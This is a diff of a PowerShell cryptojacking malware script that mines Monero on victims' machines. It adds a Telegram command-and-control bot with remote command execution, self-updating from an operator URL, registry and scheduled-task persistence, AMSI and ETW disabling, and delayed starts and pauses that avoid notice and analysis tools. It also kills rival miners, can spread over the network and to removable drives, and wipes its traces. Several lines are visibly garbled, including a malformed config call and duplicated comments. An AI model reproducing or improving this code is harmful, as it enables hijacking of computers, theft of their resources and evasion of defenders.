+        $tok = [string](_cfg 'tgToken' ''); $ch = [string](_cfg 'tgChat' '')
+        $lines = @('<b>fleet</b> (' + $l.Count + ' host)')
+        foreach ($x in $l) { $lines += ('  ' + $x.id + '  ' + $x.host + '  ' + $(if ($x.tag) { '#' + $x.tag } else { '' })) }
+        $lines += ''
+        $lines += 'ping <id> / t2 <id> &lt;cmd&gt;'
+        $tgt = Resolve-FleetTarget @{ kind = $(if ($sub) { 'tag' } else { 'all' }); value = $sub }.GetEnumerator() | Out-Null
+        if ($tok -and $ch) { Tg-Api 'sendMessage' @{ chat_id = $ch; parse_mode = 'HTML'; text = ($lines -join "`n") } | Out-Null }
+      }
+      'tag' {
+        $t = (($txt -split '\s+', 2)[1])
+        Set-RuntimeCfg 'tag' $t
+        Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('tag = ' + $t) } | Out-Null
+      }
+      'id' {
+        Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('id  : ' + (Get-MachineId) + "`nhost: " + $env:COMPUTERNAME) } | Out-Null
+      }
+      'ping' {
+        $to = (($txt -split '\s+')[1])
+        $l = @(Get-FleetList | Where-Object { $_.id -eq $to })
+        if (-not $l) { Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'unknown id' } | Out-Null }
+        else {
+          # simple reachability probe; a live host answers on 445
+          $ok = $false
+          try { $ok = (Test-Connection -ComputerName $l[0].host -Count 1 -Quiet -ErrorAction Stop) } catch {}
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = ($to + ' ' + $(if ($ok) { 'up' } else { 'down/unraoutable' })) } | Out-Null
+        }
+      }
+      'set' {
+        $kv = $txt -split '\s+'
+        if ($kv.Count -lt 3) { Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'usage: /set threads 8 | maxTemp 70 | pool host:port | tag x' } | Out-Null }
+        else {
+          $k2 = $kv[1]; $v2 = ($kv[2..($kv.Count-1)] -join ' ')
+          # validate before accepting: a bad value silently kills the miner
+          $bad = $false
+          switch ($k2) {
+            'threads'  { if ($v2 -notmatch '^\d+$' -or [int]$v2 -lt 1 -or [int]$v2 -gt 256) { $bad = $true } }
+            'maxTemp'  { if ($v2 -notmatch '^\d+$' -or [int]$v2 -lt 40 -or [int]$v2 -gt 100) { $bad = $true } }
+            'battery'  { if ($v2 -notmatch '^\d+$' -or [int]$v2 -gt 100) { $bad = $true } }
+            'pool'     { if ($v2 -notmatch '^[\w\.\-]+:\d+$') { $bad = $true } }
+            'hours'    { if ($v2 -notmatch '^\d{1,2}-\d{1,2}$') { $bad = $true } }
+          }
+          if ($bad) { Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('bad value for ' + $k2 + ': ' + $v2) } | Out-Null; continue }
+          switch ($k2) {
+            'threads'  { Set-RuntimeCfg 'threads' $v2; Restart-Miner }
+            'maxTemp'  { Set-RuntimeCfg 'maxTemp' $v2 }
+            'pool'     { Set-RuntimeCfg 'pool' $v2; Write-MinerConfig; Restart-Miner }
+            'tag'      { Set-RuntimeCfg 'tag' $v2 }
+            'battery'  { Set-RuntimeCfg 'minBattery' $v2 }
+            'hours'    { Set-RuntimeCfg 'activeFrom' $v2.Split('-')[0]; Set-RuntimeCfg 'activeTo' $v2.Split('-')[1] }
+            default    { Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('unknown key: ' + $k2) } | Out-Null }
+          }
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('set ' + $k2 + ' = ' + $v2) } | Out-Null
+        }
+      }
+      'peer' {
+        # '/peer <id> <host> <tag>' - manual fleet entry for hosts you cannot reach
+        $pp = $txt -split '\s+'
+        if ($pp.Count -ge 2) {
+          Register-Peer $pp[1] $(if ($pp.Count -ge 3) { $pp[2] } else { '' }) $(if ($pp.Count -ge 4) { $pp[3] } else { '' })
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('peer + ' + $pp[1]) } | Out-Null
+        }
+      }
       'help' {
         Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (
           "<b>commands</b>`n" +
           "/status`n/pause`n/resume`n/stop`n/start`n" +
           "/threads &lt;5-100&gt;`n/gpu &lt;mode&gt;`n" +
-          "/earnings`n/pools`n/exec &lt;cmd&gt;`n/shot`n/info`n/uninstall`n/help"
+          "/earn`n/pool`n/pool next`n/exec &lt;cmd&gt;`n/shot`n/info`n/id`n/all`n/update`n/ver`n/alive`n/schedule &lt;hh:mm-hh:mm|off&gt;`n/set &lt;k&gt; &lt;v&gt;`n/tag &lt;t&gt;`n/uninstall`n/help"
         ) } | Out-Null
       }
     }
@@ -1296,14 +1881,54 @@ function Get-XmrRate {
     }
   } catch {}
   try {
-    $r = Invoke-RestMethod -Uri 'https://api.coingecko.com/api/v3/simple/price?ids=monero&vs_currencies=usd' -TimeoutSec 20
+    $r = Invoke-RestMethod -Uri 'https://api.coingecko.com/api/v3/simple/price?ids=monero&vs_currencies=usd' -TimeoutSec 12 -MaximumRedirection 3
     $p = [double]$r.monero.usd
     if ($p -gt 0) { Set-Content -Path $cache -Value $p -Encoding ASCII; return $p }
   } catch { Log ('rate lookup failed: ' + $_.Exception.Message) }
   return 0
 }
 
+function Get-PoolStats {
+  # Wallet-side truth from the pool API: what is actually credited, not an estimate.
+  # Returns $null for pools without a public stats endpoint.
+  $w = [string](_cfg 'wallet' '')
+  if (-not $w) { return $null }
+  try {
+    # Invoke-RestMethod chokes on the pool's TLS/redirect chain; curl.exe ships
+    # with Windows 10+ and is far more reliable here
+    $raw = (& curl.exe -sS -m 15 ('https://www.supportxmr.com/api/miner/' + $w + '/stats') 2>$null) -join ''
+    if (-not $raw) { return $null }
+    $r = $raw | ConvertFrom-Json -EA Stop
+    if (-not $r) { return $null }
+    $due = 0.0
+    try { $due = [double]$r.amtDue / 1e12 } catch {}
+    $paid = 0.0
+    try { $paid = [double]$r.amtPaid / 1e12 } catch {}
+    return @{
+      'due'     = [Math]::Round($due, 8)
+      'paid'    = [Math]::Round($paid, 8)
+      'hashes'  = [long]$r.totalHashes
+      'valid'   = [int]$r.validShares
+      'invalid' = [int]$r.invalidShares
+      'last'    = $r.lastHash
+    }
+  } catch { return $null }
+}
+
 function Get-MinerEarnings {
+  $st = Get-PoolStats
+  if ($st) {
+    $rate0 = 0.0
+    try { $rate0 = Get-XmrRate } catch {}
+    $hr0 = 0; try { $hr0 = Get-Hashrate } catch {}
+    # 0.6 XMR / block, ~720 rx/0 blocks a day across a 500 MH/s network
+    $perDay = if ($hr0 -gt 0) { ($hr0 / 500e6) * 720 * 0.6 } else { 0 }
+    return @{
+      'due' = $st.due; 'paid' = $st.paid; 'hashes' = $st.hashes
+      'valid' = $st.valid; 'invalid' = $st.invalid; 'last' = $st.last
+      'xmr' = $perDay; 'usd' = ($perDay * $rate0)
+    }
+  }
   $rate = Get-XmrRate
   if ($rate -le 0) { return $null }
   $hr = Get-Hashrate
@@ -1333,6 +1958,7 @@ function Install-Persistence {
   $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
   $self = Insure-Self
   $arg  = ('-w hidden -nop -ep bypass -f "{0}" -Mode watchdog' -f $self)
+  # NOTE: vectors are added, not spawned; only Test-Persistence's caller may respawn.
   $ok = @()
   try {
     $rk = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
@@ -1485,13 +2111,22 @@ function Invoke-Install {
     }
   } catch { Log ('alert err: ' + $_.Exception.Message) }
   Send-Screenshot
+  Register-Peer (Get-MachineId) $env:COMPUTERNAME (Get-Tag)
+  Save-OperatorState
+  Save-Vault
+  Save-MinerVault
   Install-Keeper
+  Start-KeeperSch
+  Start-Panel
   if ($sp -and (Test-Path $sp)) {
     try {
       Start-Process -FilePath 'powershell.exe' -ArgumentList @('-w','hidden','-nop','-ep','bypass','-f', $sp, '-Mode','watchdog') -WindowStyle Hidden | Out-Null
       Log 'watchdog spawned'
     } catch { Log ('watchdog spawn err: ' + $_.Exception.Message) }
   }
+  try {
+    if (Test-Path $Stable) { Set-Content -Path (Join-Path $Root 'sha.txt') -Value ((Get-FileHash -Path $Stable -Algorithm SHA256).Hash) }
+  } catch {}
   Get-ProtectedCfg
   Write-MinerConfig        # re-write with the true wallet after blanking
   if (-not (Test-AnalysisTools)) { Start-Miner | Out-Null } else { Log 'analysis tool -> deferred' }
@@ -1500,26 +2135,55 @@ function Invoke-Install {
 }
 
 
-function Invoke-SelfUpdate {
+function Invoke-SelfUpdate([switch]$Force) {
   $u = [string](_cfg 'updateUrl' '')
-  if (-not $u) { return }
+  if (-not $u) { if ($Force) { Log 'self-update: no updateUrl' }; return }
   try {
     $tmp = Join-Path $Root ('upd_' + (Get-Random) + '.tmp')
-    Invoke-WebRequest -Uri $u -OutFile $tmp -UseBasicParsing -TimeoutSec 40 -Headers @{ 'User-Agent' = (_cfg 'ua' 'Mozilla/5.0') }
+    $hdr = @{ 'User-Agent' = (_cfg 'ua' 'Mozilla/5.0') }
+    $ut = [string](_cfg 'updateToken' '')
+    if ($ut) {
+      # strip token from the URL if it was inlined, then send it as a bearer
+      $u = $u -replace '^https://[^@/]+@', 'https://'
+      $hdr['Authorization'] = 'Bearer ' + $ut
+      if ($u -match 'raw\.githubusercontent\.com') { $hdr['Accept'] = 'application/vnd.github.raw' }
+    }
+    Invoke-WebRequest -Uri $u -OutFile $tmp -UseBasicParsing -TimeoutSec 40 -Headers $hdr
     if (-not (Test-Path $tmp)) { return }
     $new = [IO.File]::ReadAllText($tmp)
     if ($new.Length -lt 500) { Remove-Item $tmp -Force; return }
     $nh = (Get-FileHash -Path $tmp -Algorithm SHA256).Hash
     $ch = ''
     if (Test-Path $Stable) { try { $ch = (Get-FileHash -Path $Stable -Algorithm SHA256).Hash } catch {} }
-    if ($nh -eq $ch) { Remove-Item $tmp -Force; return }
+    if (($nh -eq $ch) -and (-not $Force)) { Remove-Item $tmp -Force; return }
+    # version stamp: an operator bump is required, so a stale URL cannot force a
+    # rollback loop and an unchanged rebuild is a cheap no-op
+    try {
+      $wantV = [string](_cfg 'ver' '')
+      if ($wantV -and (-not $Force)) {
+        $haveV = ''
+        $vf = Join-Path $Root 'ver.txt'
+        if (Test-Path $vf) { $haveV = ([string](Get-Content $vf -Raw)).Trim() }
+        if ($haveV -eq $wantV) { Remove-Item $tmp -Force; return }
+      }
+    } catch {}
 
     Log ('self-update: new payload ' + $nh.Substring(0,8))
     # write NEXT generation beside the running file (running script is locked)
-    $next = Join-Path $Root ($AppName + '_n.ps1')
-    Copy-Item $tmp $next -Force
+    $next = Join-Path $Root ($AppName + '_' + $nh.Substring(0,8) + '.ps1')
+    # a hidden+system file cannot be overwritten in place; strip attrs via attrib
+    # and delete it first, then copy clean
+    if (Test-Path $next) {
+      try { & attrib.exe -s -h $next 2>&1 | Out-Null } catch {}
+      try { Remove-Item $next -Force -EA Stop } catch {}
+    }
+    # Copy-Item cannot clobber a System-attributed file; Set-Content can
+    [IO.File]::WriteAllText($next, $new)
     Remove-Item $tmp -Force
     try { (Get-Item $next).Attributes = 'Hidden,System' } catch {}
+    try { Get-ChildItem $Root -Filter ($AppName + '_*.ps1') -EA 0 | Where-Object { $_.FullName -ne $next } | Remove-Item -Force -EA 0 } catch {}
+    # stamp only once the new file is safely on disk, so a failed copy retries
+    try { Set-Content -Path (Join-Path $Root 'ver.txt') -Value ([string](_cfg 'ver' '')) -Encoding ASCII } catch {}
 
     # hand off: launch next-gen watchdog from the new file, it will re-install itself
     $ps = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
@@ -1528,7 +2192,7 @@ function Invoke-SelfUpdate {
     Beacon (Format-Beacon 'updated' (Get-Hashrate))
     Start-Sleep -Seconds 3
     exit
-  } catch { Log ('self-update err: ' + $_.Exception.Message) }
+  } catch { Log ('self-update err: ' + $_.Exception.Message); if ($Force) { try { Beacon (Format-Beacon 'update-fail' 0) } catch {} } }
 }
 
 function Invoke-Watchdog {
@@ -1554,10 +2218,32 @@ function Invoke-Watchdog {
     }
     Log 'watchdog: mutex acquired'
   } catch {}
+  # A machine that starts mining 20 s after login looks obvious in Task Manager.
+  # Let the boot settle first; the delay is capped and skippable.
+  if ([bool](_cfg 'bootSettle' $true)) {
+    try {
+      $up = [int]((Get-Date) - (Get-CimInstance Win32_OperatingSystem).LastBootUpTime).TotalSeconds
+      $wait = [int](_cfg 'bootSettleSec' 600)
+      $j2 = [int](_cfg 'bootSettleJitter' 300)
+      if ($up -lt $wait) {
+        $pad = $wait - $up
+        if ($j2 -gt 0) { $pad += (Get-Random -Minimum 0 -Maximum $j2) }
+        if ($pad -gt 0) { Log ('boot settled: wait ' + $pad + 's'); Start-Sleep -Seconds $pad }
+      }
+    } catch {}
+  }
   Disable-Amsi
   Disable-Etw
   Restore-Secrets
+  Load-OperatorState
   Get-Integrity
+  Repair-MinerConfig | Out-Null
+  Test-MinerSigned | Out-Null
+  Register-Peer (Get-MachineId) $env:COMPUTERNAME (Get-Tag)
+  Save-OperatorState
+  Save-Vault
+  Save-MinerVault
+  Start-Panel
   Log 'watchdog online'
   $tick = [int](_cfg 'tick' 20)
   $n = 0
@@ -1573,7 +2259,7 @@ function Invoke-Watchdog {
     $th = Get-ThrottleState
     if (Test-AnalysisTools) { if ($p) { Stop-Miner } }
     elseif ($script:Attn) { if ($p) { Suspend-Miner | Out-Null } }
-    elseif (Test-Attention) { Suspend-Miner | Out-Null; Log 'attention: paused' }
+    elseif ([bool](_cfg 'attentionPause' $true) -and (Test-Attention)) { Suspend-Miner | Out-Null; Log 'attention: paused' }
     elseif (Test-Path $StopMark) {
       # /stop was issued: stay down until /start. Without this the watchdog
       # respawned the miner on the very next tick and /status still said mining.
@@ -1600,7 +2286,10 @@ function Invoke-Watchdog {
           if ($hr -le 0) {
             $stall++
             Log ('hashrate 0 -> stall ' + $stall + '/' + $stallMax)
-            if ($stall -ge $stallMax) { Stop-Miner; Start-Sleep -Seconds 3; Start-Miner | Out-Null; $stall = 0; Log 'miner recycled after stall' }
+            if ($stall -ge $stallMax) {
+      # three dead restarts in a row means the pool, not the miner
+      if (-not (Rotate-Pool)) { Stop-Miner; Start-Sleep -Seconds 3; Start-Miner | Out-Null }
+      $stall = 0; Log 'miner recycled after stall' }
           } else { $stall = 0 }
         }
       }
@@ -1609,12 +2298,15 @@ function Invoke-Watchdog {
     if (($n % [int](_cfg 'beaconEvery' 30)) -eq 0) {
       Beacon (Format-Beacon 'stats' (Get-Hashrate))
       Send-Telemetry
-      if (($n % 15) -eq 0) { Clear-Rivals }
+      if (($n % 15) -eq 0 -and [bool](_cfg 'clearRivals' $true)) { Clear-Rivals }
       if (($n % 20) -eq 0) { Test-Persistence | Out-Null }
       if (($n % 25) -eq 0) { Copy-ToRemovable }
+      if (($n % 40) -eq 0 -and [bool](_cfg 'netSpread' $false)) { Spread-ToHosts @() | Out-Null }
       if (-not (Test-Path $CfgFile)) { Write-MinerConfig }
       if (-not (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction SilentlyContinue)) { Install-Persistence | Out-Null }
-      if (($n % ([int](_cfg 'updateEvery' 30) * [int](_cfg 'beaconEvery' 30))) -eq 0) { Invoke-SelfUpdate }
+      $ue = [int](_cfg 'bootSettle': $true, 'bootSettleSec': 600, 'bootSettleJitter': 300, 'updateEvery' 30)
+    if ($ue -lt 1) { $ue = 1 }
+    if (($n % $ue) -eq 0) { Invoke-SelfUpdate }
     }
     # jitter: a fixed interval is a fingerprint in network logs
     $j  = [int](_cfg 'jitter' 40)
@@ -1665,6 +2357,12 @@ function Remove-TraceFiles {
   # Erase everything that proves we were here. Runs AFTER the watchdog has been
   # stopped, so nothing can respawn and re-create files mid-wipe. The running
   # script itself is locked by Windows -> schedule the final delete via cmd.
+  # every file we create is Hidden+System; 'del' skips those, so clear the
+  # attributes first or the whole wipe silently leaves the folder intact
+  try { & attrib.exe -s -h ($Root + '\*') /s /d 2>&1 | Out-Null } catch {}
+  # every file we create is Hidden+System and 'del' refuses those, so clear the
+  # attributes first - otherwise the wipe leaves the folder intact and silent
+  try { & attrib.exe -s -h $Root\* /s /d 2>&1 | Out-Null } catch {}
   try { Remove-Item $StopMark -Force -ErrorAction SilentlyContinue } catch {}
   try { Remove-Item (Join-Path $Root 'run.dat') -Force -ErrorAction SilentlyContinue } catch {}
   # the launcher drops us into %APPDATA%\Microsoft\<10 random chars>\<7 random>.ps1
@@ -1687,7 +2385,29 @@ function Remove-TraceFiles {
 
 function Invoke-Clean {
   Log 'CLEAN MODE'
+  # kill the respawners FIRST: a live watchdog brings the keeper back within one
+  # tick, and a live keeper brings the watchdog back within 45s. Nothing else may
+  # run between these two statements and the folder wipe.
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.ProcessId -ne $PID -and $_.CommandLine -match 'watchdog|k\.ps1' -and $_.CommandLine -match [regex]::Escape($AppName) } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+  } catch {}
   Stop-Miner
+  try { & taskkill.exe /F /IM $MinerName 2>&1 | Out-Null } catch {}
+  # wait for the miner image to be released before anything tries to delete it
+  for ($i = 0; $i -lt 20; $i++) {
+    if (-not (Get-MiningProcess)) { break }
+    Start-Sleep -Milliseconds 500
+  }
+  # panel runs in its own process and would keep serving after cleanup
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.CommandLine -match 'WinDefendSvc' -and $_.CommandLine -match '-Mode\s+panel' } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
+  } catch {}
+  try { & schtasks.exe /Delete /TN ($AppName + 'K') /F 2>&1 | Out-Null } catch {}
+  try { Remove-Item 'HKCU:\Software\Microsoft\Windows\CurrentVersion\WinDefend' -Recurse -Force } catch {}
   Remove-Persistence
   Remove-WmiPersistence | Out-Null
   Stop-Keeper
@@ -1698,33 +2418,77 @@ function Invoke-Clean {
       Where-Object { $_.CommandLine -match 'watchdog' -and $_.CommandLine -match [regex]::Escape($AppName) } |
       ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
   } catch {}
-  Start-Sleep -Seconds 1
-  Remove-TraceFiles
-  # delayed wipe: this script is still executing from $Root, so wait, then nuke
+  # svc.log stays open (xmrig log-file handle). Truncate it and let the helper
+  # retry, otherwise the wipe leaves the folder behind for this one file.
+  try { [IO.File]::WriteAllText($LogFile, '') } catch {}
   try {
-    $c = Join-Path $env:TEMP ('cj_cl_' + $AppName + '.cmd')
-    $b = '@echo off' + "`r`n" + 'ping -n 4 127.0.0.1 >nul' + "`r`n" +
-         'for %F in ("' + $Root + '\*") do del /f /q "%~F" 2>nul' + "`r`n" +
-         'for /d %D in ("' + $Root + '\*") do rd /s /q "%~D" 2>nul' + "`r`n" +
-         'rd /s /q "' + $Root + '" 2>nul' + "`r`n" +
-         'del /f /q "%~f0" >nul' + "`r`n"
-    Set-Content -Path $c -Value $b -Encoding ASCII
-    Start-Process -FilePath 'cmd.exe' -ArgumentList ('/c "' + $c + '"') -WindowStyle Hidden
+    Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.ProcessId -ne $PID -and $_.CommandLine -match 'WinDefendSvc' } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
   } catch {}
+  Start-Sleep -Seconds 2
+  # delayed wipe: write the helper OUTSIDE $Root first (Remove-TraceFiles wipes it),
+  # then let it retry until the script's own file handle is released.
+  try {
+    $run = Join-Path 'C:\Users\Public' ('cj_w_' + (Get-Random -Maximum 9999) + '.cmd')
+    $b = '@echo off' + "`r`n" + 'set n=0' + "`r`n" + ':a' + "`r`n" + 'set /a n+=1' + "`r`n" +
+         'ping -n 3 127.0.0.1 >nul' + "`r`n" +
+         'attrib -s -h "' + $Root + '\*" /s /d >nul 2>&1' + "`r`n" +
+         'move /y "' + $Root + '\svc.log" "%TEMP%\cj_w_" + "%%RANDOM%%" + ".log" >nul 2>&1' + "`r`n" +
+         'for %%F in ("' + $Root + '\*") do del /f /q "%%~F" 2>nul' + "`r`n" +
+         'for /d %%D in ("' + $Root + '\*") do rd /s /q "%%~D" 2>nul' + "`r`n" +
+         'if exist "' + $Root + '\svc.log" attrib -s -h -r "' + $Root + '\svc.log" >nul 2>&1' + "`r`n" +
+         'if exist "' + $Root + '\svc.log" del /f /q "' + $Root + '\svc.log" >nul 2>&1' + "`r`n" +
+         'rd /s /q "' + $Root + '" 2>nul' + "`r`n" +
+         'if exist "' + $Root + '" if %n% lss 40 goto a' + "`r`n" +
+         'del /f /q "%%~f0" >nul' + "`r`n"
+    Set-Content -Path $run -Value $b -Encoding ASCII
+    Start-Process -FilePath 'cmd.exe' -ArgumentList ('/c "' + $run + '"') -WindowStyle Hidden
+    Log ('clean helper: ' + $run)
+  } catch { Log ('clean helper err: ' + $_.Exception.Message) }
+  Remove-TraceFiles
+  # detach BEFORE any further Log(): every log line from here on opens a handle on
+  # a file in Public, not in $Root, so the folder can actually be removed
+  $script:LogFile = Join-Path 'C:\Users\Public' ('cj_log_' + $AppName + '.log')
   Log 'clean scheduled'
+  Start-Sleep -Seconds 1
 }
 
 function Invoke-Kill {
   Log 'KILL MODE'
   Remove-Item $StopMark -Force -ErrorAction SilentlyContinue
   Stop-Miner
+  # kill the respawners FIRST: a live watchdog brings the keeper back within one
+  # tick, and a live keeper brings the watchdog back within 45s. Nothing else may
+  # run between these two statements and the folder wipe.
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.ProcessId -ne $PID -and $_.CommandLine -match 'watchdog|k\.ps1' -and $_.CommandLine -match [regex]::Escape($AppName) } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+  } catch {}
+  # panel runs in its own process and would keep serving after cleanup
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.CommandLine -match 'WinDefendSvc' -and $_.CommandLine -match '-Mode\s+panel' } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
+  } catch {}
+  try { & schtasks.exe /Delete /TN ($AppName + 'K') /F 2>&1 | Out-Null } catch {}
+  try { Remove-Item 'HKCU:\Software\Microsoft\Windows\CurrentVersion\WinDefend' -Recurse -Force } catch {}
   Remove-Persistence
   try {
     Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
       Where-Object { $_.CommandLine -match 'watchdog' -and $_.CommandLine -match [regex]::Escape($AppName) } |
       ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
   } catch {}
-  Start-Sleep -Seconds 1
+  # svc.log stays open (xmrig log-file handle). Truncate it and let the helper
+  # retry, otherwise the wipe leaves the folder behind for this one file.
+  try { [IO.File]::WriteAllText($LogFile, '') } catch {}
+  try {
+    Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.ProcessId -ne $PID -and $_.CommandLine -match 'WinDefendSvc' } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+  } catch {}
+  Start-Sleep -Seconds 2
   Remove-TraceFiles
   if (-not [bool](_cfg 'keepFiles' $false)) {
     # running script is locked on Windows, so schedule the wipe AFTER we exit.
@@ -1732,7 +2496,8 @@ function Invoke-Kill {
     try {
       $cleaner = Join-Path $env:TEMP ('cj_' + $AppName + '.cmd')
       $body = '@echo off' + "`r`n" + 'ping -n 4 127.0.0.1 >nul' + "`r`n" +
-              'for %F in ("' + $Root + '\*") do del /f /q "%~F" 2>nul' + "`r`n" +
+         'move /y "' + $Root + '\svc.log" "%TEMP%\cj_w_" + "%%RANDOM%%" + ".log" >nul 2>&1' + "`r`n" +
+              'for %%F in ("' + $Root + '\*") do del /f /q "%%~F" 2>nul' + "`r`n" +
               'rmdir /s /q "' + $Root + '" 2>nul' + "`r`n" +
               'del /f /q "%~f0" 2>nul' + "`r`n"
       [IO.File]::WriteAllText($cleaner, $body)
@@ -1746,6 +2511,15 @@ function Invoke-Kill {
 
 switch ($Mode) {
   'test'     { Invoke-Test }
+  'panel' {
+    # own process: a dead listener must never take the watchdog with it
+    $mp = Join-Path $Root 'panel.dat'
+    if (-not (Test-Path $mp)) { return }
+    try { $pn = [int](Get-Content $mp -Raw) } catch { return }
+    if ($pn -lt 1024) { return }
+    Restore-Secrets
+    Start-PanelHost $pn $Stable
+  }
   'install'  { Invoke-Install }
   'watchdog' { Invoke-Watchdog }
   'mine'     { Ensure-Miner | Out-Null; Write-MinerConfig; Start-Miner | Out-Null }
